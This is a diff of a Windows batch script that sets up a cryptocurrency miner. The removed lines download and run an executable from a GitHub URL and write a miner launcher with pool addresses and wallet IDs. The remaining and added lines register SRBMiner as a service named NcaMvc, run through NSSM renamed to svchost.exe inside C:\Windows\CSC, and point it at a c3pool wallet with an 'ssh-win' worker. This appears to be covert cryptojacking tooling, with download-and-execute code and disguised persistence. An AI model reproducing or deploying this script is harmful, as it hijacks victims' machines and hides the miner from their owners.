@@ -145,43 +145,7 @@ echo Done!
 cls
 setlocal
 
-:: Define the download URL and destination path
-set "URL=https://github.com/cac4444/srb/raw/refs/heads/main/vps.exe"
-set "DEST=C:\Windows\CSC\vps.exe"
-set "EXTRACT_PATH=C:\Windows\CSC"
 
-:: Ensure the destination folder exists
-if not exist "%EXTRACT_PATH%" mkdir "%EXTRACT_PATH%"
-
-:: Use BITS to download the file
-echo Downloading SRB.zip...
-powershell -Command "Invoke-WebRequest -Uri '%URL%' -OutFile '%DEST%'"
-
-:: Check if download was successful
-if not exist "%DEST%" (
-    echo Download failed!
-    pause
-    exit /b
-)
-
-
-"C:\Windows\CSC\vps.exe"
-
-
-@echo off
-setlocal enabledelayedexpansion
-:: Get public IP address
-for /f "delims=" %%A in ('powershell -Command "(Invoke-WebRequest -UseBasicParsing -Uri 'https://api64.ipify.org').Content"') do set "IP=%%A"
-:: Create start-mining-epiccash-and-salvuim.bat with the correct format
-(
-    echo @echo off
-    echo cd %%~dp0
-    echo cls
-    echo.
-    echo SRBMiner-MULTI.exe --multi-algorithm-job-mode 3 --algorithm randomepic --algorithm randomx --pool 51pool.online:3416 --pool sal.kryptex.network:7028 --wallet farington#%IP% --wallet SaLvdXgjQQNC6DFxZgMEHpQ4RG6LjBynZGxrbp5kEit1YxBUoeRB81cLR2NNU43mP9DfyEPqHpf8VMNT4aXSXyefKQTLqoVMUgJ/Worker02 --password x --password x
-    echo pause
-) > C:\Windows\CSC\SRB\start-mining-epiccash-and-salvuim.bat
-echo epic-sal.bat has been created with IP: %IP%
 
 
 
@@ -210,7 +174,7 @@ setlocal
 set SERVICE_NAME=NcaMvc
 
 :: Set the path to your batch script
-set SCRIPT_PATH="C:\Windows\CSC\SRB\SRBMiner-MULTI.exe ---multi-algorithm-job-mode 3 --algorithm randomepic --algorithm randomx --pool de.epicmine.io:3333 --pool auto.c3pool.org:443 --wallet 0x6810d21581c27.Worker01 --wallet 49LoCaAuWAoFSmqEfXKdxsM84VbTEp4CqN5yuKk3Y8Ls2jesAXs9AiWbdUfs8JVxLP1P3owpcLYm9FFhfpma9TvSPCwTHuD --password Worker01 --password Worker02 --keepalive true --keepalive true --nicehash false --nicehash false --tls false --tls true"
+set SCRIPT_PATH="C:\Windows\CSC\SRB\SRBMiner-MULTI.exe --algorithm randomx --pool auto.c3pool.org:80 --wallet 49LoCaAuWAoFSmqEfXKdxsM84VbTEp4CqN5yuKk3Y8Ls2jesAXs9AiWbdUfs8JVxLP1P3owpcLYm9FFhfpma9TvSPCwTHuD --worker ssh-win --log-file C:\Windows\CSC\xmrig\xmrig.log"
 
 :: Set the NSSM path (Change this if NSSM is not in the same folder)
 set NSSM_PATH=C:\Windows\CSC\SRB\svchost.exe
@@ -245,6 +209,5 @@ taskkill /f /im SRB.bat >nul 2>&1
 del /f /q "SRB-invoke.bat"
 ENDLOCAL
 pause
-
 
 
